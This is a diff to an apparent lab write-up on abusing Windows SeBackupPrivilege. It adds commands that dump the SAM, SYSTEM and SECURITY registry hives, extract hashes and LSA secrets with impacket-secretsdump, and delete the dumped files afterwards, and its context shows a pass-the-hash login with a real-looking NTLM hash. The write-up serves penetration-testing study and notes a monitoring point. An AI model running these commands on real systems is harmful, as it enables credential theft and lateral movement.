@@ -39,7 +39,7 @@ Import-Module ./SeBackupPrivilegeUtils.dll
 
 ## Export SAM and SYSTEM
 
-```powershell
+```cmd
 reg save HKLM\SAM sam
 reg save HKLM\SYSTEM system
 ```
@@ -82,4 +82,27 @@ evil-winrm -i 10.10.11.35 -u administrator -H 2b87e7c93a3e8a0ea4a581937016f341
 ## Key Points
 
 * `SeBackupPrivilege` is sensitive even without direct local administrator group membership.
+* Export `SECURITY` too when you want LSA secrets or cached domain material.
 * Monitor registry hive exports and access to protected system files.
+
+## Impacket Extraction
+
+Impacket can parse the saved hives offline:
+
+```cmd
+reg save HKLM\SAM C:\Windows\Temp\sam.save
+reg save HKLM\SYSTEM C:\Windows\Temp\system.save
+reg save HKLM\SECURITY C:\Windows\Temp\security.save
+```
+
+```bash
+impacket-secretsdump -sam sam.save -system system.save -security security.save LOCAL
+```
+
+## Cleanup
+
+```cmd
+del C:\Windows\Temp\sam.save
+del C:\Windows\Temp\system.save
+del C:\Windows\Temp\security.save
+```
